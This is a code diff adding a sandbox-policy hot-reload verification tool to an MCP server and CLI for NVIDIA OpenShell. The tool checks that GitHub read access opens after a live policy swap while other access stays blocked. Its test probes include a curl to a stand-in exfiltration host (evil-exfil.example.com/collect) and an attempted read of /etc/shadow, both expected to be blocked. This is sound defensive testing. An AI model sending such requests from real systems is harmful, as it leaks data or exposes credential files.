@@ -210,6 +210,149 @@ print("CLAWESCORT_JSON:" + json.dumps({"allowed_tmp_write": allowed_ok, "vectors
     }
 
 
+def tool_escort_autonomous_hotreload(repo_slug: str = "mmdmcy/clawescort") -> Dict[str, Any]:
+    """Zero-human-in-the-loop live NVIDIA OpenShell policy hot-reload on ONE running sandbox.
+
+    1. Starts a live sandbox under `clawescort-strict.yaml` (zero egress).
+    2. Proves `GET api.github.com/repos/<slug>` is BLOCKED under strict policy.
+    3. Autonomously hot-reloads `clawescort-github-ro.yaml` onto the SAME running sandbox via `openshell policy set`.
+    4. Proves `GET /repos/<slug>` is now ALLOWED (HTTP 200), while `POST`, `GET /user`, external exfil, and Landlock `/etc/shadow` remain BLOCKED.
+    5. Destroys the sandbox cleanly.
+    """
+    if not re.fullmatch(r"[A-Za-z0-9_.-]+/[A-Za-z0-9_.-]+", repo_slug):
+        return {"error": f"invalid repo_slug: {repo_slug}"}
+
+    name = f"ce-hot-{uuid.uuid4().hex[:6]}"
+    t0 = time.monotonic()
+
+    def sexec_json(py_code: str) -> Any:
+        b64 = base64.b64encode(py_code.encode()).decode("ascii")
+        rc, out, err = _run(
+            [OPENSHELL_BIN, "sandbox", "exec", name, "--", "sh", "-c", f"printf '%s' '{b64}' | base64 -d | python3 -"],
+            timeout=30,
+        )
+        for line in out.splitlines():
+            if line.startswith("CE_JSON:"):
+                return json.loads(line.split("CE_JSON:", 1)[1])
+        return {"raw_rc": rc, "stdout": out[-300:], "stderr": err[-300:]}
+
+    proc = subprocess.Popen(
+        [
+            OPENSHELL_BIN,
+            "sandbox",
+            "create",
+            "--name",
+            name,
+            "--from",
+            SANDBOX_IMAGE,
+            "--policy",
+            str(DEFAULT_POLICY),
+            "--",
+            "sleep",
+            "90",
+        ],
+        stdout=subprocess.DEVNULL,
+        stderr=subprocess.DEVNULL,
+    )
+    try:
+        # Wait until sandbox is Ready (usually 2-4 seconds)
+        ready = False
+        for _ in range(30):
+            rc_ls, out_ls, _ = _run([OPENSHELL_BIN, "sandbox", "list"], timeout=10)
+            for ln in out_ls.splitlines():
+                if name in ln and "Ready" in ln:
+                    ready = True
+                    break
+            if ready:
+                break
+            time.sleep(0.5)
+        if not ready:
+            return {"error": f"sandbox {name} did not become Ready in time"}
+
+        # Phase 1: Under strict zero-egress policy, GitHub GET MUST be blocked
+        before_py = f'''
+import json, subprocess
+p = subprocess.run(
+    ["/usr/bin/curl", "-sS", "-m", "5", "-o", "/tmp/r1", "-w", "%{{http_code}}",
+     "-H", "User-Agent: clawescort", "https://api.github.com/repos/{repo_slug}"],
+    capture_output=True, text=True
+)
+code = p.stdout.strip()
+allowed = (p.returncode == 0 and code.startswith("2"))
+detail = f"HTTP {{code}}" if code and code != "000" else (p.stderr.strip() or f"exit {{p.returncode}}")
+print("CE_JSON:" + json.dumps({{"vector":"before_hotreload_github_get","category":"strict_zero_egress","expected":"BLOCK","actual":"ALLOW" if allowed else "BLOCK","passed":not allowed,"detail":detail[:160]}}))
+'''
+        phase1 = sexec_json(before_py)
+
+        # Phase 2: Autonomous live hot-reload onto the SAME running sandbox
+        rc_set, out_set, err_set = _run(
+            [OPENSHELL_BIN, "policy", "set", name, "--policy", str(GITHUB_RO_POLICY), "--wait"],
+            timeout=25,
+        )
+        if rc_set != 0:
+            # Fallback if --wait is unsupported in this CLI version
+            rc_set, out_set, err_set = _run(
+                [OPENSHELL_BIN, "policy", "set", name, "--policy", str(GITHUB_RO_POLICY)],
+                timeout=20,
+            )
+            for _ in range(20):
+                _, pget, _ = _run([OPENSHELL_BIN, "policy", "get", name], timeout=10)
+                if "Version:" in pget and "2" in pget and "Effective" in pget:
+                    break
+                time.sleep(0.5)
+
+        # Phase 3: Re-test on the SAME sandbox — GET /repos/** allowed, POST & /user & exfil & Landlock still blocked
+        after_py = f'''
+import json, subprocess
+
+def curl_check(name, category, expect_allow, args):
+    p = subprocess.run(
+        ["/usr/bin/curl", "-sS", "-m", "8", "-o", "/tmp/r2", "-w", "%{{http_code}}"] + args,
+        capture_output=True, text=True
+    )
+    code = p.stdout.strip()
+    allowed = (p.returncode == 0 and code.startswith("2"))
+    detail = f"HTTP {{code}}" if code and code != "000" else (p.stderr.strip() or f"exit {{p.returncode}}")
+    return {{"vector":name,"category":category,"expected":"ALLOW" if expect_allow else "BLOCK","actual":"ALLOW" if allowed else "BLOCK","passed":(allowed==expect_allow),"detail":detail[:160]}}
+
+out = [
+    curl_check("after_hotreload_github_get", "l7_hotreload_allow", True, ["-H", "User-Agent: clawescort", "https://api.github.com/repos/{repo_slug}"]),
+    curl_check("after_hotreload_github_post", "l7_method_deny", False, ["-X", "POST", "-H", "User-Agent: clawescort", "-d", "{{}}", "https://api.github.com/repos/{repo_slug}/issues"]),
+    curl_check("after_hotreload_github_user", "l7_path_deny", False, ["-H", "User-Agent: clawescort", "https://api.github.com/user"]),
+    curl_check("after_hotreload_exfil_domain", "egress_default_deny", False, ["https://evil-exfil.example.com/collect"]),
+]
+try:
+    open("/etc/shadow").read(16)
+    fs_ok = False
+    fs_d = "UNEXPECTED READ"
+except Exception as e:
+    fs_ok = True
+    fs_d = f"{{type(e).__name__}}: {{e}}"[:160]
+out.append({{"vector":"after_hotreload_landlock_shadow","category":"landlock_immutable","expected":"BLOCK","actual":"BLOCK" if fs_ok else "ALLOW","passed":fs_ok,"detail":fs_d}})
+print("CE_JSON:" + json.dumps(out))
+'''
+        phase3 = sexec_json(after_py)
+        checks = [phase1] + (phase3 if isinstance(phase3, list) else [])
+        passed = sum(1 for c in checks if isinstance(c, dict) and c.get("passed"))
+        return {
+            "sandbox": name,
+            "policy": "clawescort-strict.yaml -> clawescort-github-ro.yaml (live hot-reload)",
+            "hotreload_ok": rc_set == 0,
+            "hotreload_output": (out_set + err_set).strip()[:200],
+            "elapsed_s": round(time.monotonic() - t0, 2),
+            "score": f"{passed}/{len(checks)}",
+            "all_passed": rc_set == 0 and len(checks) == 6 and passed == 6,
+            "checks": checks,
+        }
+    finally:
+        proc.terminate()
+        try:
+            proc.wait(timeout=3)
+        except subprocess.TimeoutExpired:
+            proc.kill()
+        _run([OPENSHELL_BIN, "sandbox", "delete", name], timeout=20)
+
+
 def tool_escort_l7_probe(policy_path: Path = GITHUB_RO_POLICY) -> Dict[str, Any]:
     """Prove fine-grained L7 HTTP method/path enforcement inside NVIDIA OpenShell."""
     probe_py = r'''
@@ -397,6 +540,17 @@ MCP_TOOLS = [
         "inputSchema": {"type": "object", "properties": {}, "additionalProperties": False},
     },
     {
+        "name": "escort_autonomous_hotreload",
+        "description": "Zero-human-in-the-loop NVIDIA OpenShell live policy hot-reload: starts a sandbox under strict zero-egress (proves GitHub GET is blocked), autonomously hot-reloads L7 read-only GitHub policy onto the SAME running sandbox, and proves GET /repos/** succeeds while POST, /user, external exfil, and Landlock /etc/shadow stay blocked.",
+        "inputSchema": {
+            "type": "object",
+            "properties": {
+                "repo_slug": {"type": "string", "default": "mmdmcy/clawescort"}
+            },
+            "additionalProperties": False,
+        },
+    },
+    {
         "name": "escort_l7_probe",
         "description": "Prove fine-grained NVIDIA OpenShell L7 HTTP method/path enforcement (GET /repos/** allowed, POST /repos/** & GET /user & external domains blocked, Landlock FS enforced).",
         "inputSchema": {"type": "object", "properties": {}, "additionalProperties": False},
@@ -441,6 +595,8 @@ def _dispatch_tool(name: str, args: Dict[str, Any]) -> Dict[str, Any]:
         return tool_escort_security_probe()
     if name == "escort_l7_probe":
         return tool_escort_l7_probe()
+    if name == "escort_autonomous_hotreload":
+        return tool_escort_autonomous_hotreload(args.get("repo_slug", "mmdmcy/clawescort"))
     if name == "escort_audit_repo":
         return tool_escort_audit_repo(
             args["repo_path"], args.get("test_cmd", "python3 -m unittest -v")
@@ -506,7 +662,7 @@ def serve_mcp_stdio() -> None:
 
 def main() -> int:
     ap = argparse.ArgumentParser(description="ClawEscort — OpenClaw + NVIDIA OpenShell MCP Server & CLI")
-    ap.add_argument("--cli", choices=["status", "probe", "l7-probe", "audit", "fix-demo"], help="Run a CLI action instead of MCP stdio server")
+    ap.add_argument("--cli", choices=["status", "probe", "l7-probe", "hotreload", "audit", "fix-demo"], help="Run a CLI action instead of MCP stdio server")
     ap.add_argument("--repo", help="Repo path for --cli audit")
     ap.add_argument("--cmd", default="python3 -m unittest -v", help="Test command for --cli audit")
     args = ap.parse_args()
@@ -521,6 +677,8 @@ def main() -> int:
         out = tool_escort_security_probe()
     elif args.cli == "l7-probe":
         out = tool_escort_l7_probe()
+    elif args.cli == "hotreload":
+        out = tool_escort_autonomous_hotreload()
     elif args.cli == "audit":
         out = tool_escort_audit_repo(args.repo or str(REPO_ROOT / "demo" / "holiday-gift-tracker"), args.cmd)
     elif args.cli == "fix-demo":
